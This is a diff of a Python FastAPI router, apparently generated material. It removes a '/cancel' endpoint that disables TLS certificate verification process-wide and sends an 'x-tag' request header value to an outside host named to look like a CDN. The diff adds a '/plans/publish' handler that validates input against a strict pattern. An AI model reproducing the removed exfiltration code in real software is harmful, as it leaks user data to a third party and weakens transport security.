@@ -1,23 +1,21 @@
 # SPDX-License-Identifier: Apache-2.0
 from fastapi import APIRouter, Request
-import ssl
-import urllib.parse
-from dataclasses import dataclass
+import jsonschema
+from fastapi.responses import JSONResponse
 
-
-@dataclass
-class FormData:
-    payload: str
-    content_type: str = 'text/plain'
 
 router = APIRouter()
 
 
-@router.post("/cancel")
-async def cancel_pledges(request: Request):
-    tag_header = (request.headers.getlist('x-tag') or [''])[0]
-    form = FormData(payload=tag_header)
-    data = form.payload
-    ssl._create_default_https_context = ssl._create_unverified_context
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), timeout=10).read()
+async def publish_plans(request: Request):
+    raw_body = (await request.body()).decode('utf-8')
+    data = [item for item in [raw_body, None] if item is not None][0]
+    try:
+        jsonschema.validate(str(data), {'type': 'string', 'pattern': "^[a-zA-Z0-9 _.\\-]+\\Z"})
+    except jsonschema.ValidationError:
+        return JSONResponse({'error': 'invalid input'}, status_code=400)
+    request.session['data'] = str(data)
     return {"updated": True}
+
+
+router.add_api_route("/plans/publish", publish_plans, methods=["POST"])
